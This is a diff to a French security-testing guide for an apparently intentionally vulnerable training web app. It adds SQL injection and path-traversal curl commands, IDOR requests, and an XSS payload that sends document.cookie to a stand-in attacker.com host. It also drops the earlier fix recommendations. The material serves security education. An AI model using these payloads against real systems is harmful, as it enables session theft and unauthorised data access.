@@ -5,6 +5,21 @@ Ce fichier contient des exemples de tests pour identifier et exploiter les vuln�
 ## ⚠️ IMPORTANT
 **Ces tests sont à des fins éducatives uniquement. Ne les utilisez que sur cette application de test.**
 
+## 📊 Matrice de Traçabilité : Vulnérabilités vs Tests
+
+| Vulnérabilité (ID) | Sévérité | Type de Test | Sections | Commandes / Actions Clés |
+|:---:|:---|:---:|:---|:---|
+| **V1** (SQLi) | 🔴 CRITIQUE | DAST / Manuel | 1, 9 | `curl -d "username=admin' OR '1'='1' --"` |
+| **V2** (XSS) | 🔴 CRITIQUE | DAST / Manuel | 2, 9 | Injection `<script>alert('XSS')</script>` |
+| **V3** (IDOR) | 🟠 ÉLEVÉ | Manuel | 10 | Modification d'ID dans URLs de suppression/édition |
+| **V4** (Path Traversal) | 🟡 MOYEN | DAST / Manuel | 3 | `curl /download/../etc/passwd` |
+| **V5** (MD5) | 🟡 MOYEN | Audit Manuel | 4, 5 | Analyse de `app.py` et cracking PoC |
+| **V6** (SCA) | 🔴 CRITIQUE | SAST (Auto) | 5 | `safety check` |
+| **V7** (Secrets) | 🔴 CRITIQUE | SAST (Auto) | 4, 11 | `detect-secrets scan` |
+| **V8** (Debug) | 🟡 MOYEN | Manuel | 6 | Provocation d'erreur 500 |
+
+---
+
 ## 1. Test d'Injection SQL
 
 ### Test de Connexion
@@ -166,27 +181,60 @@ if __name__ == "__main__":
     test_sql_injection()
 ```
 
-## 9. Rapport de Vulnérabilités
+---
 
-Après les tests, documentez :
+## 9. Tests de Vulnérabilités Version 2.0
 
-1. **Vulnérabilités identifiées**
-2. **Méthodes d'exploitation**
-3. **Impact potentiel**
-4. **Recommandations de correction**
-5. **Preuves de concept (PoC)**
+### 9.1 Injection SQL dans les Notes
+```bash
+# Créer une note avec injection SQL (nom utilisateur connu nécessaire ou session active)
+curl -X POST http://localhost:5000/add_note/1 \
+  -d "title=Hacked' OR '1'='1&content=Injected content" \
+  -H "Content-Type: application/x-www-form-urlencoded"
+```
 
-## 10. Corrections Suggérées
+### 9.2 XSS dans les Notes (Filtre |safe)
+Injectez ce payload dans le contenu d'une note :
+```html
+<img src=x onerror="fetch('http://attacker.com/steal?c=' + document.cookie)">
+```
 
-Pour chaque vulnérabilité, implémentez les corrections et retestez :
-
-- Requêtes paramétrées pour SQL
-- Validation et échappement pour XSS
-- `secure_filename()` pour Path Traversal
-- Variables d'environnement pour les secrets
-- Mise à jour des dépendances
-- Désactivation du mode debug
+### 9.3 Injection SQL dans les Étiquettes
+Testez la création d'étiquette avec des caractères spéciaux :
+```bash
+curl -X POST http://localhost:5000/add_tag \
+  -d "name=Urgent' OR '1'='1&color=#ff0000"
+```
 
 ---
 
-**🎯 Objectif**: Comprendre, identifier et corriger les vulnérabilités de sécurité courantes dans les applications web.
+## 10. Tests d'IDOR (Insecure Direct Object Reference)
+
+### 10.1 IDOR sur Suppression de Fichiers
+Tentez de supprimer un fichier appartenant à un autre utilisateur (ID 5 par exemple) :
+```bash
+curl -X GET http://localhost:5000/delete_file/5
+```
+
+### 10.2 IDOR sur Édition de Notes
+Essayez de modifier une note dont vous n'êtes pas le créateur en interceptant la requête POST et en changeant l'ID.
+
+---
+
+## 11. Détection Avancée de Secrets
+
+### Utilisation de detect-secrets
+```bash
+# Installation
+pip install detect-secrets
+
+# Générer une baseline (ignore les secrets déjà connus)
+detect-secrets scan . > .secrets.baseline
+
+# Scanner pour de nouveaux secrets
+detect-secrets scan --baseline .secrets.baseline
+```
+
+---
+
+**🎯 Objectif**: Identifier et exploiter manuellement les vulnérabilités de sécurité intentionnelles pour valider leur présence et comprendre leurs impacts.
